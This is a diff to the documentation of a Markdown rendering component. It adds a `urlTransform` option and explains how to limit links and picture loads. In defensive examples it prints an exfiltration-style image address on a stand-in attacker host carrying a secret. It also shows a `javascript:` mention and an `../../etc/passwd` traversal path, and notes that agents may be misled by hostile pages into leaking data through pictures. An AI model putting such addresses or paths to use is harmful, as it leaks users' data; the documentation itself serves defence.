@@ -132,13 +132,52 @@ Pictures in a row show as one [Image grid](/components/image-grid/). A press ope
 
 For a text whose pictures you don't load, spread `imageLinks` into your components, such as `{...imageLinks, heading: ChatHeading}`. It sets both `image` and `images`: each picture becomes a link named by its description, and a run of pictures stays in the line.
 
+## Addresses
+
+Pass `urlTransform` to decide each address in the text: every link's, also from a reference definition or an autolink, and every picture's. It gets the address as the text has it, whether it's a `link` or an `image`, and the address Markdown would use, or `null` where Markdown would make no link or picture. A bare `www.example.com` reaches it as `http://www.example.com`, and an email address as `mailto:` and the address. Return the address Markdown would use to keep it, another one in its place, or `null` for none. A link then shows its label, a picture its description.
+
+Markdown checks what you return as it checks the text. A link goes only to a web or mail address, a picture loads only from a web address, and either may go to a path on your own site, such as `/files/chart.png`, without `.` or `..` segments. Anything else, such as `javascript:`, `data:` or `//other.example`, makes no link or picture. So does an error your function throws, which Markdown reports. A local link that gets no address stays local, for your `link` component. A diagram's links don't go through `urlTransform`.
+
+A picture loads as it shows, so whoever wrote its address learns what the address carries. Load pictures only from hosts you trust:
+
+```tsx
+import type {UrlTransform} from '@earendil-works/elanor-markdown/core';
+
+const pictureHosts = new Set(['images.example.com']);
+
+// `![](https://attacker.example/p.png?d=SECRET)` loads nothing, and has no description to show.
+const trustedPictures: UrlTransform = (url, kind, defaultUrl) => {
+  if (kind === 'link' || defaultUrl === null) return defaultUrl;
+  return pictureHosts.has(URL.parse(defaultUrl)?.hostname ?? '') ? defaultUrl : null;
+};
+
+<Markdown text={answer.text} urlTransform={trustedPictures} />;
+```
+
+A proxy of yours hides the reader's address and cookies, but it still fetches the address, and with it what the address carries. To load no pictures at all, spread `imageLinks` into your components instead.
+
+A path on your own site serves what the text names in your app, such as the pictures an agent's session wrote and its links to your app's pages:
+
+```ts
+// `out/chart.png` loads from `/files/raw?path=out%2Fchart.png`, `pi://sessions/42` opens `/sessions/42`.
+const sessionAddresses: UrlTransform = (url, kind, defaultUrl) => {
+  if (kind === 'image' && defaultUrl === null) return `/files/raw?path=${encodeURIComponent(url)}`;
+  if (kind === 'link' && url.startsWith('pi://')) return `/${url.slice('pi://'.length)}`;
+  return defaultUrl;
+};
+```
+
+Your file route checks each path before it serves it. The default `link` component opens a path in a new tab, as it opens any page. To open your app's pages in place, pass a `link` component of yours. Its `target.href`, and an `image` component's `src`, may now be a path: give `new URL` a base, such as `new URL(href, location.href)`. Both are a `SafeHref`, the type of the addresses Markdown checked, and so is the address your function gets.
+
+Markdown calls your function each time a block parses, again with every update while a text streams in. Keep it pure and cheap. Define it outside your component: a new function renders every block again, and Markdown warns about it in development. A function that needs your app's state, such as the session it shows, comes from `useCallback`, with that state as its dependencies. When that state changes, every block renders again, and the warning shows once.
+
 ## What stays text
 
 The text may come from anyone, also through an agent that read a page written to mislead it. Raw HTML shows as written, except a few tags without attributes, such as `<kbd>` and `<sub>`. Only web and mail addresses become links, and they open in a new tab, with neither this page nor its address. Pictures load only from web addresses. A link to a local path shows its label as text: render it yourself, such as a file chip, with a `link` component of yours.
 
 What's left is the app's to check:
 
-- A picture loads from its address as it shows, so whoever wrote the address learns what it carries, such as what an agent put in it. For text from an agent or a language model, use `imageLinks`, or `image` and `images` components that load only from addresses you allow.
+- A picture loads from its address as it shows, so whoever wrote the address learns what it carries, such as what an agent put in it. For text from an agent or a language model, use a `urlTransform` that loads pictures only from hosts you trust, or `imageLinks`.
 - Mentions, file references and local links are as written: `@javascript:alert(1)` refers to the path `alert(1)` in the place `javascript`, and `@host:../../etc/passwd` to `../../etc/passwd`. Check each before your app acts on it, such as opening a file.
 - A renderer of your own for `mathEngine` writes HTML that shows as it is: it must escape the TeX it shows and write nothing that runs or loads.
 
